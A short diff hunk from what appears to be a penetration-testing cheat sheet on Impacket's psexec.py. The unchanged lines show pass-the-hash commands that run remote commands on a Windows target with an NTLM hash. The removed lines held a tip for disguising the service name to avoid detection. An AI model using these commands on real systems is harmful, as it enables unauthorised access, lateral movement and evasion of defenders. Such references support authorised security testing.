@@ -232,8 +232,6 @@ psexec.py '<DOMAIN>/<USER>@<TARGET>' -hashes :<NTLM_HASH> 'cmd.exe /c whoami && 
 # Use C$ share instead of ADMIN$
 psexec.py '<DOMAIN>/<USER>@<TARGET>' -hashes :<NTLM_HASH> -path C:\Windows
 
-# Specify service name (avoid default detection)
-psexec.py '<DOMAIN>/<USER>@<TARGET>' -hashes :<NTLM_HASH> -service-name 'WinUpdSvc'
 ```
 
 ### PsExec Artifacts
